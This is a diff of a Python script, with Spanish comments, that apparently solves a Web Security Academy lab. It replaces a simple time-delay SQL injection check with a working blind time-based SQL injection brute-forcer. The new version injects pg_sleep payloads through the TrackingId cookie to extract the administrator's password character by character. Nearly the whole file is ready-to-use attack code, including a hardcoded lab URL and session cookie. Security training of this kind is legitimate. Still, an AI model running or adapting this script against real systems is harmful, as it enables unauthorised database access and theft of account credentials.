@@ -1,56 +1,56 @@
-
-#!/usr/bin/env python3
-
+from pwn import *
 import requests
+import signal
 import time
-import urllib3
+import sys
+import string
 
-urllib3.disable_warnings(
-    urllib3.exceptions.InsecureRequestWarning
-)
+def def_handler(sig, frame):
+    print("\n\n[!] Saliendo...\n")
+    sys.exit(1)
 
-# Configuración del laboratorio
-url = "URL_DE_TU_LABORATORIO"
-tracking_id = "TRACKING_ID"
+signal.signal(signal.SIGINT, def_handler)
 
-DELAY = 1.5
-THRESHOLD = 1.3
+URL = "https://0ae1001e049411fe80b1675700f40033.web-security-academy.net/"
+INITIAL_TRACKING_ID = "fCpeGIdh5pUjsZLy"
+SESSION_COOKIE = "1PPm06yOxDFLoVngCpcPBS0tIR5Ub0cs"
+characters = string.ascii_lowercase + string.digits
 
-session = requests.Session()
+def make_request():
+    password = ""
 
-def test_delay():
+    p1 = log.progress("Fuerza bruta")
+    p1.status("Iniciando ataque de fuerza bruta...")
+    time.sleep(1)
 
-    payload = "' || (SELECT pg_sleep(1.5)) || '"
+    p2 = log.progress("Password")
 
-    cookies = {
-        "TrackingId": tracking_id + payload
-    }
+    for position in range(1, 21): #rango de password 
+        for character in characters:
+            payload = (
+                f"' || (SELECT CASE WHEN (SUBSTRING(password,{position},1)='{character}') "
+                f"THEN pg_sleep(5) ELSE pg_sleep(0) END FROM users WHERE username='administrator') || '"
+            )
 
-    print("[+] Probando posible SQLi Time-based...")
+            cookies = {
+                "TrackingId": INITIAL_TRACKING_ID + payload,
+                "session": SESSION_COOKIE,
+            }
 
-    try:
-        start = time.perf_counter()
+            p1.status(f"Posición {position} | Probando: '{character}'")
 
-        response = session.get(
-            url,
-            cookies=cookies,
-            verify=False,
-            timeout=10
-        )
+            time_start = time.time()
+            try:
+                requests.get(URL, cookies=cookies, timeout=15)
+            except requests.RequestException as e:
+                p1.status(f"Error de red: {e}")
+                continue
+            time_end = time.time()
 
-        elapsed = time.perf_counter() - start
-
-        print(f"[+] Código HTTP: {response.status_code}")
-        print(f"[+] Tiempo de respuesta: {elapsed:.2f} segundos")
-
-        if elapsed >= THRESHOLD:
-            print("[!] Retraso compatible con pg_sleep detectado.")
-        else:
-            print("[-] No se observó el retraso esperado.")
-
-    except requests.RequestException as error:
-        print(f"[!] Error: {error}")
-
+            if time_end - time_start > 4:
+                password += character
+                p2.status(password)
+                break
 
 if __name__ == "__main__":
-    test_delay()
+    make_request()
